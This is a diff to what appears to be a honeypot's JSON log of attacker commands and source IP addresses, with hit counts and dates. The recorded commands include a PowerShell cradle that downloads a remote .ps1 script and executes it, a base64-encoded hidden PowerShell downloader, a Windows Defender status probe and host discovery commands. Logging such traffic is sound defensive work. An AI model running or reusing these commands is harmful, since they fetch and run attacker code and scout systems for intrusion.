@@ -4809,21 +4809,21 @@
       "answered_by": "canned"
     },
     {
+      "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
+      "category": "download",
+      "times_seen": 162,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-23",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %SystemRoot%\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 162,
       "distinct_sources": 2,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
-      "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
-      "category": "download",
-      "times_seen": 159,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-23",
-      "last_seen": "2026-12-25",
       "answered_by": "canned"
     },
     {
@@ -4937,7 +4937,7 @@
     {
       "command": "echo pong",
       "category": "other",
-      "times_seen": 67,
+      "times_seen": 68,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
@@ -45948,6 +45948,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "sc query WinDefend \u0026 reg query \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "set /a 431*317\u0026echo U=%USERDOMAIN%\\%USERNAME%",
       "category": "discovery",
       "times_seen": 2,
@@ -58386,6 +58395,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "hostname \u003e C:\\Windows\\Temp\\n14a31aec.txt 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
       "command": "hostname \u003e C:\\Windows\\Temp\\o_sjbu1f.txt 2\u003e\u00261",
       "category": "discovery",
       "times_seen": 1,
@@ -58672,6 +58690,15 @@
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
       "answered_by": "llm"
+    },
+    {
+      "command": "powershell -nop -c \"[System.Net.Dns]::GetHostByName($env:COMPUTERNAME).HostName\" \u003e C:\\Windows\\Temp\\n5f177852.txt 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-25",
+      "last_seen": "2026-12-25",
+      "answered_by": "canned"
     },
     {
       "command": "powershell -nop -w hidden -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJAB1AD0AJwBoAHQAdABwADoALwAv\u003choneypot\u003eQAnADsAdAByAHkAewAkAHcAPQBbAEEAYwB0AGkAdgBhAHQAbwByAF0AOgA6AEMAcgBlAGEAdABlAEkAbgBzAHQAYQBuAGMAZQAoAFsAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0AF0AKQA7ACQAcwA9ACQAdwAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwAx",
@@ -60791,7 +60818,7 @@
       "ip": "103.211.110.10",
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-25",
-      "requests": 812,
+      "requests": 822,
       "kind": "exploit",
       "source": "observed"
     },
@@ -61216,7 +61243,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-25",
-      "requests": 6027,
+      "requests": 6090,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -61783,7 +61810,7 @@
       "ip": "158.101.73.70",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-25",
-      "requests": 819,
+      "requests": 840,
       "kind": "exploit",
       "source": "observed"
     },
@@ -63472,7 +63499,7 @@
       "ip": "194.5.82.144",
       "first_seen": "2026-12-17",
       "last_seen": "2026-12-25",
-      "requests": 6,
+      "requests": 7,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -64940,8 +64967,8 @@
     {
       "ip": "45.115.26.69",
       "first_seen": "2026-12-21",
-      "last_seen": "2026-12-21",
-      "requests": 20,
+      "last_seen": "2026-12-25",
+      "requests": 28,
       "kind": "exploit",
       "user_agents": [
         "WinDiag/1.0"
@@ -66349,7 +66376,7 @@
       "ip": "95.214.181.8",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-25",
-      "requests": 860,
+      "requests": 862,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
